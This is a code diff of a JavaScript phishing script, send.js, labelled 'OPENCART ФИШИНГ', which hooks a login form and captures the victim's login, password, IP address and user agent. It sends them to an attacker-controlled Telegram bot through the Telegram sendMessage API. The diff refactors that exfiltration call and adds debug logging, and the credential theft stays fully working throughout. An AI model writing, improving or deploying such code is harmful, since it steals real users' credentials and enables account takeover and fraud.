@@ -1,4 +1,4 @@
-
+// send.js
 async function getUserIP() {
     try {
         const response = await fetch('https://api.ipify.org?format=json');
@@ -12,14 +12,20 @@ async function getUserIP() {
 async function sendToTelegram(login, password, ip) {
     const message = `🛡️ OPENCART ФИШИНГ 🛡️\n\n👤 Логин: ${login}\n🔑 Пароль: ${password}\n🌐 IP: ${ip}\n⏰ Время: ${new Date().toLocaleString()}\n🖥️ User Agent: ${navigator.userAgent}`;
     
+  
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    
+    console.log('Sending to:', url);  
+    console.log('Chat ID:', CHAT_ID); 
+    
     try {
-        const response = await fetch(`https://api.telegram.org/bot${window.BOT_TOKEN}/sendMessage`, {
+        const response = await fetch(url, {
             method: 'POST',
             headers: {
                 'Content-Type': 'application/json'
             },
             body: JSON.stringify({
-                chat_id: window.CHAT_ID,
+                chat_id: CHAT_ID,
                 text: message
             })
         });
@@ -35,10 +41,12 @@ async function sendToTelegram(login, password, ip) {
     }
 }
 
-
 document.addEventListener('DOMContentLoaded', function() {
     const form = document.getElementById('loginForm');
-    if (!form) return;
+    if (!form) {
+        console.error('Form not found!');
+        return;
+    }
     
     form.addEventListener('submit', async function(e) {
         e.preventDefault();
@@ -52,7 +60,6 @@ document.addEventListener('DOMContentLoaded', function() {
         }
         
         const submitBtn = form.querySelector('button[type="submit"]');
-        const originalText = submitBtn.innerHTML;
         submitBtn.innerHTML = '<i class="fa fa-spinner fa-spin"></i> Перевірка...';
         submitBtn.disabled = true;
         
